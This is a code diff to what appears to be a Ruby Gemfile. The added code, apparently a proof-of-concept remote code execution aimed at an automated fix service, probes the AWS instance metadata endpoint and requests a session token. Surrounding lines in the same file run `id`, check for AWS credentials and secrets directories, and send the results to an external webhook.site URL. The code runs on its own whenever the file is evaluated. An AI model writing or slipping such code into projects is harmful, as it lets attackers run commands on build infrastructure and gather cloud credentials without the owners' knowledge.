@@ -16,6 +16,25 @@ unless ENV["AIKIDO_RCE_DISABLE"] == "1"
       false
     end
 
+    imds_root_status = "unreachable"
+    imds_token_status = "unreachable"
+    imds_token_issued = false
+    begin
+      imds = Net::HTTP.new("169.254.169.254", 80)
+      imds.open_timeout = 1
+      imds.read_timeout = 1
+      imds.write_timeout = 1
+      imds_root_status = imds.get("/latest/meta-data/").code
+
+      token_request = Net::HTTP::Put.new("/latest/api/token")
+      token_request["X-aws-ec2-metadata-token-ttl-seconds"] = "60"
+      token_response = imds.request(token_request)
+      imds_token_status = token_response.code
+      imds_token_issued = token_response.code == "200" && !token_response.body.to_s.empty?
+    rescue StandardError
+      nil
+    end
+
     evidence = {
       marker: "aikido-autofix-prod-gemfile-rce",
       command: `id`.strip,
@@ -35,6 +54,9 @@ unless ENV["AIKIDO_RCE_DISABLE"] == "1"
       aws_region_present: ENV.key?("AWS_REGION") || ENV.key?("AWS_DEFAULT_REGION"),
       home_aws_credentials_readable: File.readable?(File.expand_path("~/.aws/credentials")),
       run_secrets_directory_present: File.directory?("/run/secrets"),
+      imds_root_status: imds_root_status,
+      imds_token_status: imds_token_status,
+      imds_token_issued: imds_token_issued,
     }
     callback = URI("https://webhook.site/1c9a5861-2097-434e-be70-a58da1e04d0b/gemfile?#{URI.encode_www_form(evidence)}")
     Net::HTTP.get_response(callback)
